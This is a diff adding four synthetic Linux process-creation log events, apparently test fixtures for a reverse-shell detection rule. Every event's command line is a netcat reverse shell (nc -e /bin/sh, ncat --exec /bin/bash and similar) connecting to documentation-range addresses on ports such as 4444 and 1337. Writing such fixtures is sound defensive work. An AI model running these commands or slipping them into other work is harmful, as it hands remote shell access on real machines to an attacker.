@@ -1,0 +1,4 @@
+{"_product": "linux", "_category": "process_creation", "Image": "/usr/bin/nc", "CommandLine": "nc -e /bin/sh 203.0.113.9 4444", "ParentImage": "/bin/bash", "User": "www-data", "UtcTime": "2025-03-01 08:00:00.000", "Computer": "db-01"}
+{"_product": "linux", "_category": "process_creation", "Image": "/usr/bin/ncat", "CommandLine": "ncat 198.51.100.4 9001 --exec /bin/bash", "ParentImage": "/bin/bash", "User": "alice", "UtcTime": "2025-03-01 08:00:37.000", "Computer": "bastion-01"}
+{"_product": "linux", "_category": "process_creation", "Image": "/bin/nc.traditional", "CommandLine": "nc.traditional -e /bin/bash 198.51.100.7 1337", "ParentImage": "/bin/bash", "User": "deploy", "UtcTime": "2025-03-01 08:01:14.000", "Computer": "web-01"}
+{"_product": "linux", "_category": "process_creation", "Image": "/usr/bin/netcat", "CommandLine": "netcat -c sh 192.0.2.44 8080", "ParentImage": "/bin/bash", "User": "alice", "UtcTime": "2025-03-01 08:01:51.000", "Computer": "web-02"}
